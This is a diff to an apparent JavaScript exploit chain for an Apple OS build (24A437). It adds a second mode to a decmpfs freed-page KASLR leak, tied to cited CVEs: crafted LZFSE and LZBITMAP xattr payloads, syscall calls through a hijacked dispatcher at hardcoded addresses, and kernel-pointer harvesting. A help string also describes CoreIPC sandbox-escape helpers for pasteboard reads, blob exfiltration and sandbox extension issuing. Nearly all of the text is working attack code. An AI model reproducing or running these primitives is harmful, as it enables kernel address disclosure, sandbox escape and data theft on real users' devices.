@@ -1512,24 +1512,90 @@
              names: Object.keys(B2_NAMES) };
   }
 
-  /* ---- Decmpfs/LZFSE KASLR leak / file primitives (Air 24A437) -----------
+  /* ---- Decmpfs/LZFSE + LZBITMAP KASLR leak / file primitives (Air 24A437)
    *
    * Reusable building blocks for the freed-page decmpfs disclosure:
    *   containerPath()  -> own PluginKit container root
    *   openFile()       -> create a fresh file (O_CREAT; no O_EXCL)
    *   mkstempFile()    -> _mkstemp_dprotected_np alternative (0600)
-   *   setXattr()       -> com.apple.decmpfs 58-byte truncated-bvxn stream
+   *   setXattr()       -> com.apple.decmpfs LZFSE (58-byte truncated-bvxn,
+   *                       default) or LZBITMAP (370-byte ZBM period-0) stream
    *   setCompressed()  -> fsetattrlist(ATTR_CMN_FLAGS, UF_COMPRESSED)
    *   fstat()          -> st_flags/st_size check
    *   readOnce()       -> 64 KiB pread into a JS ArrayBuffer
    *   closeFd()/unlinkPath()
    *   one()/run()      -> full fresh-file sample + foreign-page/frame-chain stats
+   *
+   * Modes: opts.mode = "lzfse" (CVE-2026-132470, default) or "lzbitmap"
+   * (CVE-2026-113910).  Both use the same inline decmpfs/UPL path; analysis
+   * plain length is 698 (LZFSE known prefix) vs 0 (LZBITMAP stale page).
    */
   var KASLR_PLAIN = 698;
   var KASLR_SIZE = 65536;
   var KASLR_XATTR_HEX =
     "66706d630b00000000000100000000006276786eba02000030000000e00a" +
     "808182838485868788898a8b8c8d8e8f90919293949596979899381a";
+  function makeLzbitmapXattr() {
+    var out = new Uint8Array(370);
+    out.set([0x66, 0x70, 0x6d, 0x63, 13, 0, 0, 0,
+             0, 0, 1, 0, 0, 0, 0, 0,
+             0x5a, 0x42, 0x4d, 0x09], 0);
+    function put24(off, v) {
+      out[off] = v & 0xff; out[off + 1] = (v >> 8) & 0xff;
+      out[off + 2] = (v >> 16) & 0xff;
+    }
+    function chunk(off) {
+      put24(off + 0, 172);      /* chunk length */
+      put24(off + 3, 32768);    /* decoded length */
+      put24(off + 6, 15);       /* literals end: none */
+      put24(off + 9, 16);       /* periods end: one byte, period 0 */
+      put24(off + 12, 17);      /* bitmaps end: one byte, 0x00 all copies */
+      for (var i = 0; i < 138; i++) out[off + 17 + i] = 0xff;
+      out[off + 17] = 0x31;     /* block 0 sets period 0 */
+      out[off + 154] = 0xbf;    /* remaining control nibbles */
+    }
+    chunk(20); chunk(192); put24(364, 6); /* terminator */
+    return out;
+  }
+  var LZBITMAP_XATTR_HEX = hexOf(makeLzbitmapXattr());
+  var KASLR_DEFAULT_MODE = "lzfse";
+  var KASLR_MODES = {
+    lzfse: {
+      id: "lzfse", name: "LZFSE", cve: "CVE-2026-132470",
+      compressionType: 11, plain: 698, xattrBytes: 58,
+      xattrHex: KASLR_XATTR_HEX,
+      summary: "LZFSE inline (type 11) · 58-byte xattr · 698-byte plaintext prefix"
+    },
+    lzbitmap: {
+      id: "lzbitmap", name: "LZBITMAP", cve: "CVE-2026-113910",
+      compressionType: 13, plain: 0, xattrBytes: 370,
+      xattrHex: LZBITMAP_XATTR_HEX,
+      summary: "LZBITMAP inline (type 13) · 370-byte xattr · no plaintext prefix"
+    }
+  };
+  function normKaslrMode(v) {
+    if (v === undefined || v === null || v === "") return KASLR_DEFAULT_MODE;
+    var s = String(v).trim().toLowerCase().replace(/[-_]/g, "");
+    if (s === "lzfse") return "lzfse";
+    if (s === "lzbitmap") return "lzbitmap";
+    return null;
+  }
+  function kaslrModeInfo(v) {
+    var id = normKaslrMode(v);
+    if (!id) return null;
+    var m = KASLR_MODES[id];
+    return { id: m.id, name: m.name, cve: m.cve,
+             compressionType: m.compressionType, plain: m.plain,
+             xattrBytes: m.xattrBytes, summary: m.summary };
+  }
+  function kaslrModesCompact() {
+    var out = {};
+    for (var id in KASLR_MODES) {
+      if (Object.prototype.hasOwnProperty.call(KASLR_MODES, id))
+        out[id] = kaslrModeInfo(id);
+    }
+    return out;
+  }
   /* 24A437 libsystem_kernel __DATA_DIRTY,__common static _errno.  The
    * libsystem syscall stubs (_open/_openat/_open_dprotected_np/_ftruncate/
    * _rename/_unlink/...) all route failures through _cerror_nocancel, which
@@ -1593,6 +1659,24 @@
     function fail(e, extra) {
       var o = { ok: false, e: e };
       if (extra) for (var k in extra) if (extra[k] !== undefined) o[k] = extra[k];
+      return o;
+    }
+    function modeForOpts(opts, fallbackMode) {
+      var raw = opts && (opts.mode !== undefined ? opts.mode : opts.bug);
+      if ((raw === undefined || raw === null || raw === "") &&
+          fallbackMode !== undefined && fallbackMode !== null)
+        raw = fallbackMode;
+      var id = normKaslrMode(raw);
+      if (!id)
+        return { ok: false, e: "bad-mode",
+                 mode: raw == null ? null : String(raw) };
+      return { ok: true, id: id, info: KASLR_MODES[id] };
+    }
+    function withMode(opts, id) {
+      var o = {};
+      if (opts) for (var k in opts)
+        if (Object.prototype.hasOwnProperty.call(opts, k)) o[k] = opts[k];
+      o.mode = id;
       return o;
     }
     function bytesOfHex(h) {
@@ -1809,23 +1893,32 @@
     }
 
     function setXattr(fd, opts) {
+      var mr = modeForOpts(opts);
+      if (!mr.ok) return mr;
       var name = (opts && opts.name) || "com.apple.decmpfs";
       var val = (opts && opts.value != null) ?
         (typeof opts.value === "string" ? bytesOfHex(opts.value) : opts.value) :
-        bytesOfHex(KASLR_XATTR_HEX);
-      if (val.length > 0x200) return fail("xattr-len", { len: val.length });
+        bytesOfHex(mr.info.xattrHex);
+      if (val.length > 0x200)
+        return fail("xattr-len", { len: val.length, mode: mr.id });
+      var eb = ensureBuf();
+      if (!eb.ok) return eb;
+      eb.view.set(val, 0);
       var nb = cstr(name);
       var r = b2.call("fsetxattr",
-        { x0: BigInt(fd), x1: "h+0x1200", x2: "h+0x1240",
+        { x0: BigInt(fd), x1: "h+0x1200", x2: eb.data,
           x3: BigInt(val.length), x4: 0n, x5: 0n }, {
           prepare: function (c) {
-            return c.writeBytes(0x1200, nb) && c.writeBytes(0x1240, val);
+            return c.writeBytes(0x1200, nb);
           }
         });
-      if (!r.ok) return fail("call", { r: r });
+      if (!r.ok) return fail("call", { r: r, mode: mr.id });
       if (retInt(r) !== 0)
-        return fail("fsetxattr", { raw: retRaw(r), errno: errnoValue(win), r: r });
-      return { ok: true, raw: retRaw(r), size: val.length, name: name };
+        return fail("fsetxattr", { raw: retRaw(r), errno: errnoValue(win),
+                                  r: r, mode: mr.id });
+      return { ok: true, raw: retRaw(r), size: val.length, name: name,
+               mode: mr.id, cve: mr.info.cve,
+               compressionType: mr.info.compressionType };
     }
 
     function setCompressed(fd, opts) {
@@ -1978,7 +2071,11 @@
       return "0x" + (h || "0");
     }
     function analyze(bytes, opts) {
-      var plain = (opts && opts.plain) || KASLR_PLAIN;
+      var mr = modeForOpts(opts);
+      if (!mr.ok) return mr;
+      var plain = (opts && opts.plain != null) ?
+        Number(opts.plain) : mr.info.plain;
+      if (!isFinite(plain) || plain < 0) plain = mr.info.plain;
       var band = (opts && opts.kvaBand) || state.kvaBand;
       var size = bytes.length;
       var nz = 0, foreign = 0, firstForeign = -1;
@@ -2070,7 +2167,8 @@
           }
         }
       }
-      return { ok: true, size: size, nonzero: nz, foreign: foreign,
+      return { ok: true, size: size, mode: mr.id, cve: mr.info.cve,
+               plain: plain, nonzero: nz, foreign: foreign,
                firstForeign: firstForeign, pageNonzero: pages,
                pageForeign: pageForeign, kptrCount: kptrCount,
                kptrSamples: kptrs, bandLos: bandLos,
@@ -2085,31 +2183,39 @@
       opts = opts || {};
       var fd = (sess && typeof sess === "object") ? sess.fd : sess;
       if (fd == null) return fail("no-fd");
-      var res = { ok: false, fd: fd };
+      var fallbackMode = (sess && typeof sess === "object") ? sess.mode : null;
+      var mr = modeForOpts(opts, fallbackMode);
+      if (!mr.ok) return mr;
+      var o2 = withMode(opts, mr.id);
+      var res = { ok: false, fd: fd, mode: mr.id, cve: mr.info.cve };
       if (sess && typeof sess === "object" && sess.path) res.path = sess.path;
-      var sx = setXattr(fd, opts);
+      var sx = setXattr(fd, o2);
       res.xattr = sx;
       if (!sx.ok) return res;
-      var sc = setCompressed(fd, opts);
+      var sc = setCompressed(fd, o2);
       res.flag = sc;
       if (!sc.ok) return res;
-      if (opts.verify) res.fstat = fstat(fd);
-      var rd = readOnce(fd, opts);
+      if (o2.verify) res.fstat = fstat(fd);
+      var rd = readOnce(fd, o2);
       if (!rd.ok) { res.read = rd; return res; }
       res.read = { ok: true, n: rd.n };
-      res.stats = analyze(rd.view, opts);
-      if (opts.returnBytes) res.bytes = new Uint8Array(rd.view);
-      if (opts.returnHex) res.hex = hexOf(rd.view);
+      res.stats = analyze(rd.view, o2);
+      if (o2.returnBytes) res.bytes = new Uint8Array(rd.view);
+      if (o2.returnHex) res.hex = hexOf(rd.view);
       res.ok = true;
       return res;
     }
 
     function openSession(opts) {
       opts = opts || {};
-      var mk = mkstempFile(opts);
+      var mr = modeForOpts(opts);
+      if (!mr.ok) return mr;
+      var o2 = withMode(opts, mr.id);
+      var mk = mkstempFile(o2);
       if (!mk.ok) return mk;
       var sess = { ok: true, fd: mk.fd, fds: mk.fds, path: mk.path,
-                   template: mk.template, ino: mk.ino };
+                   template: mk.template, ino: mk.ino,
+                   mode: mr.id, cve: mr.info.cve };
       sess.sample = function (o) { return sampleOn(sess, o); };
       sess.close = function () { return closeFds(sess.fds); };
       sess.unlink = function () { return unlinkPath(sess.path); };
@@ -2119,35 +2225,38 @@
 
     function one(opts) {
       opts = opts || {};
-      var useOpen = !!(opts.useOpen || opts.path);
-      var pathRes = useOpen ? (opts.path ? { ok: true, path: opts.path } :
-        uniquePath(opts)) : null;
-      var res = { ok: false };
+      var mr = modeForOpts(opts);
+      if (!mr.ok) return mr;
+      var o2 = withMode(opts, mr.id);
+      var useOpen = !!(o2.useOpen || o2.path);
+      var pathRes = useOpen ? (o2.path ? { ok: true, path: o2.path } :
+        uniquePath(o2)) : null;
+      var res = { ok: false, mode: mr.id, cve: mr.info.cve };
       var opened = null;
       try {
-        if (!useOpen) opened = mkstempFile(opts);
+        if (!useOpen) opened = mkstempFile(o2);
         else {
           if (!pathRes.ok) return pathRes;
           res.path = pathRes.path;
-          opened = openFile(pathRes.path, opts);
+          opened = openFile(pathRes.path, o2);
         }
         if (!opened.ok) return opened;
         res.fd = opened.fd;
         res.fds = opened.fds || [opened.fd];
         res.path = opened.path || res.path;
-        var sx = setXattr(res.fd, opts);
+        var sx = setXattr(res.fd, o2);
         res.xattr = sx;
         if (!sx.ok) return res;
-        var sc = setCompressed(res.fd, opts);
+        var sc = setCompressed(res.fd, o2);
         res.flag = sc;
         if (!sc.ok) return res;
         res.fstat = fstat(res.fd);
-        var rd = readOnce(res.fd, opts);
+        var rd = readOnce(res.fd, o2);
         if (!rd.ok) { res.read = rd; return res; }
         res.read = { ok: true, n: rd.n };
-        res.stats = analyze(rd.view, opts);
-        if (opts.returnBytes) res.bytes = new Uint8Array(rd.view);
-        if (opts.returnHex) res.hex = hexOf(rd.view);
+        res.stats = analyze(rd.view, o2);
+        if (o2.returnBytes) res.bytes = new Uint8Array(rd.view);
+        if (o2.returnHex) res.hex = hexOf(rd.view);
         res.ok = true;
         return res;
       } catch (e) {
@@ -2158,7 +2267,7 @@
         } else if (opened && opened.fd != null) {
           try { res.close = closeFd(opened.fd); } catch (eC) {}
         }
-        if (opts.unlink && res.path) {
+        if (o2.unlink && res.path) {
           try { res.unlink = unlinkPath(res.path); } catch (eU) {}
         }
       }
@@ -2166,24 +2275,28 @@
 
     function run(n, opts) {
       opts = opts || {};
+      var mr = modeForOpts(opts);
+      if (!mr.ok) return mr;
+      var o2 = withMode(opts, mr.id);
       n = Number(n || 0);
-      var reuse = opts.reuse !== false;
-      var out = { ok: false, requested: n, done: 0, successes: 0, reused: reuse,
+      var reuse = o2.reuse !== false;
+      var out = { ok: false, mode: mr.id, cve: mr.info.cve,
+                  requested: n, done: 0, successes: 0, reused: reuse,
                   totalForeign: 0, samplesWithForeign: 0,
                   totalChainPages: 0, totalKptrs: 0, maxChain: 0,
                   samples: [] };
       var t0 = Date.now();
-      var maxMs = opts.maxMs == null ? 30000 : Number(opts.maxMs);
+      var maxMs = o2.maxMs == null ? 30000 : Number(o2.maxMs);
       var sess = null;
       try {
         if (reuse) {
-          sess = openSession(opts);
+          sess = openSession(o2);
           if (!sess.ok) { out.e = sess.e; out.session = sess; return out; }
           out.path = sess.path; out.fd = sess.fd;
         }
         for (var i = 0; i < n; i++) {
           if (maxMs > 0 && Date.now() - t0 > maxMs) { out.budget = true; break; }
-          var r = reuse ? sampleOn(sess, opts) : one(opts);
+          var r = reuse ? sampleOn(sess, o2) : one(o2);
           out.done++;
           var st = r.stats || null;
           if (r.ok) {
@@ -2196,9 +2309,10 @@
               if (st.chainBest > out.maxChain) out.maxChain = st.chainBest;
             }
           }
-          if (opts.keep) out.samples.push(r);
+          if (o2.keep) out.samples.push(r);
           else {
             out.samples.push({ ok: r.ok, e: r.e, path: r.path,
+              mode: r.mode || mr.id,
               foreign: st ? st.foreign : null,
               nonzero: st ? st.nonzero : null,
               chainPages: st ? st.chainPages : null,
@@ -2206,12 +2320,12 @@
               kptrCount: st ? st.kptrCount : null,
               flags: r.fstat && r.fstat.ok ? r.fstat.flags : null });
           }
-          if (!r.ok && opts.stopOnError) break;
+          if (!r.ok && o2.stopOnError) break;
         }
       } finally {
         if (sess) {
           try { out.close = sess.close(); } catch (eC) {}
-          if (opts.unlink) { try { out.unlink = sess.unlink(); } catch (eU) {} }
+          if (o2.unlink) { try { out.unlink = sess.unlink(); } catch (eU) {} }
         }
       }
       out.elapsedMs = Date.now() - t0;
@@ -2230,8 +2344,12 @@
         rows[req[i]] = g || { ok: false, why: "missing" };
         if (!g || !g.ok) all = false;
       }
-      return { ok: all, base: base, gates: rows, xattrHex: KASLR_XATTR_HEX,
+      return { ok: all, base: base, gates: rows,
+               defaultMode: KASLR_DEFAULT_MODE,
+               modes: kaslrModesCompact(),
+               xattrHex: KASLR_XATTR_HEX,
                constants: { plain: KASLR_PLAIN, size: KASLR_SIZE,
+                            mode: KASLR_DEFAULT_MODE,
                             kvaBand: "0x" + state.kvaBand.toString(16) } };
     }
 
@@ -2240,6 +2358,14 @@
       PLAIN: KASLR_PLAIN,
       SIZE: KASLR_SIZE,
       XATTR_HEX: KASLR_XATTR_HEX,
+      LZBITMAP_XATTR_HEX: LZBITMAP_XATTR_HEX,
+      DEFAULT_MODE: KASLR_DEFAULT_MODE,
+      MODES: kaslrModesCompact(),
+      modeInfo: kaslrModeInfo,
+      xattrForMode: function (m) {
+        var id = normKaslrMode(m);
+        return id ? KASLR_MODES[id].xattrHex : null;
+      },
       gates: gates,
       containerPath: containerPath,
       uniquePath: uniquePath,
@@ -4511,7 +4637,7 @@
                 hp.b2 = "sys.b2.{gates,call,mmap,machVmUpdate,selfTest} -- Air 24A437 true x0-x5 B2 dispatcher (CG 0x1e8fd8938/0x1e8fdb650, setter 0x2d2905c68 copies), full 6-arg _mmap and _mach_vm_update helpers; named calls include open/mkstempDprotected/fsetxattr/fsetattrlist/pread/close/fstat64/unlink/sandboxContainerPathForPid";
                 hp.mmap = "sys.mmap(optsOrPositional) -- alias of sys.b2.mmap, full six-argument _mmap wrapper (addr,len,prot,flags,fd,off); safe validation; legacy fixed anonymous page wrapper remains at sys.mmapLegacy/sys.mapPage/sys.mmapFixed";
                 hp.errno = "sys.errno() / sys.errnoName(n) -- read the 24A437 static libsystem _errno (0x2702346c8+S) after a failed B2 syscall call to distinguish ENOSPC/EACCES/EPERM/EINVAL/etc; returns {ok,value,name,addr,S}; KASLR file-primitive failures also include numeric errno";
-                hp.kaslr = "sys.kaslr.{gates,containerPath,openFile,mkstempFile,openSession,sampleOn,setXattr,setCompressed,fstat,readOnce,closeFd,closeFds,ftruncateFd,truncatePath,unlinkPath,analyze,one,run} -- LZFSE/decmpfs freed-page KASLR leak building blocks (58-byte bvxn xattr, fsetattrlist UF_COMPRESSED, 64 KiB pread, foreign-page/frame-chain stats); ftruncateFd/truncatePath shrink pressure temp files to 1 byte because unlink is sandbox-denied";
+                hp.kaslr = "sys.kaslr.{gates,containerPath,openFile,mkstempFile,openSession,sampleOn,setXattr,setCompressed,fstat,readOnce,closeFd,closeFds,ftruncateFd,truncatePath,unlinkPath,analyze,one,run} -- decmpfs freed-page KASLR leak building blocks; opts.mode=\"lzfse\" (CVE-2026-132470, default: 58-byte bvxn xattr, plain=698) or \"lzbitmap\" (CVE-2026-113910: 370-byte ZBM period-0 xattr, plain=0), same fsetattrlist UF_COMPRESSED + 64 KiB pread + foreign-page/frame-chain stats; ftruncateFd/truncatePath shrink pressure temp files to 1 byte because unlink is sandbox-denied";
                 hp.coreipc = "sys.coreipc.{gates,anchor,netAnchor,wake,netWake,send,sendNet,pumpIncoming,sendSyncRead,title,urlbar,grantPaths,grantPasteboard,registerBlob,registerBlobURL,bindBlob,registerFileBlob,pasteboardChangeCount,pasteboardReadString,pasteboardReadBuffer,pasteboardAllItemInfo,pasteboardTypes,clipboardString,clipboardURL,readGrantTokens,consumeSandboxExtension,consumeGrantedToken,issueSandboxExtension,parseSandboxToken} -- A1 Connection+0x48 freeze/patch/wake CoreIPC sender (parent+Net), bounded incoming pump, fake PendingSyncReply pasteboard reads, blob 0x026d/0x0269 exfil and sandbox extension helpers";
               }
             }
@@ -4531,6 +4657,12 @@
     B2_NAMES: B2_NAMES,
     COREIPC_ADDR: COREIPC_ADDR,
     ERRNO_ADDR: "0x" + ERRNO_ADDR.toString(16),
+    KASLR_XATTR_HEX: KASLR_XATTR_HEX,
+    LZBITMAP_XATTR_HEX: LZBITMAP_XATTR_HEX,
+    KASLR_DEFAULT_MODE: KASLR_DEFAULT_MODE,
+    KASLR_MODES: KASLR_MODES,
+    normKaslrMode: normKaslrMode,
+    kaslrModeInfo: kaslrModeInfo,
     readErrno: readErrno,
     errnoName: errnoName,
     makeApi: makeApi,
